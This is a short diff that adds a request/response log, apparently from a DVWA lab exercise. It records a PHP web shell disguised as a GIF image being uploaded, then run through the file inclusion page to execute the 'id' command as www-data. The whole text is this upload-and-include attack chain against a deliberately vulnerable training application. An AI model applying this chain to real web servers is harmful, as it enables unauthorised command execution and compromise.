@@ -1,0 +1,8 @@
+REQUEST:  POST /vulnerabilities/upload/  (uploaded=fileshell.jpg : GIF89a header + PHP)
+Cookie:   PHPSESSID=…; security=high
+
+RESPONSE (verbatim excerpt):
+<pre>../../hackable/uploads/fileshell.jpg succesfully uploaded!</pre>
+
+REQUEST:  GET /vulnerabilities/fi/?page=file://.../hackable/uploads/fileshell.jpg&cmd=id   (FI high chain)
+RESPONSE: shell:uid=33(www-data) gid=33(www-data) groups=33(www-data)
